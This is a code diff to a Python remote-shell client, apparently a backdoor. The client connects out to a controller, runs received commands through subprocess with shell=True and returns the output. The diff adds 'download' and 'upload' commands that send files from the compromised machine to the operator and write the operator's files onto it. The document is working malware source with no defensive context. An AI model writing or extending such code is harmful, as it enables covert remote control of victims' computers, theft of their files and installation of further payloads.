@@ -32,6 +32,30 @@ def connection ():
         except:
             connection()
 
+def downloadFile(fileName):
+    with open(fileName, 'wb') as file:
+        socketConnection.settimeout(1)
+        chunk = socketConnection.recv(1024)
+        while chunk:
+            file.write(chunk)
+            try:
+                chunk = socketConnection.recv(1024)
+            except socket.timeout as e:
+                break   
+    socketConnection.settimeout(None)
+
+def uploadFile(fileName):
+    with open(fileName, 'rb') as file:
+        socketConnection.settimeout(1)
+        chunk = file.read(1024)
+        while chunk:
+            socketConnection.send(chunk)
+            try:
+                chunk = file.read(1024)
+            except socket.timeout as e:
+                break
+    socketConnection.settimeout(None)
+
 def shell():
     while True:
         command = reliableRecv()
@@ -41,6 +65,12 @@ def shell():
             os.chdir(command[3:])
         elif command.lower() == 'clear':
             pass
+        elif command[:8].lower() == 'download':
+            fileName = command[9:]
+            uploadFile(fileName)
+        elif command[:6].lower() == 'upload':
+            fileName = command[7:]
+            downloadFile(fileName)
         else:
             execute = subprocess.Popen(command, 
                                        shell=True, 
@@ -51,4 +81,4 @@ def shell():
             result = result.decode()
             reliableSend(result)
 
-connection ()
+connection()
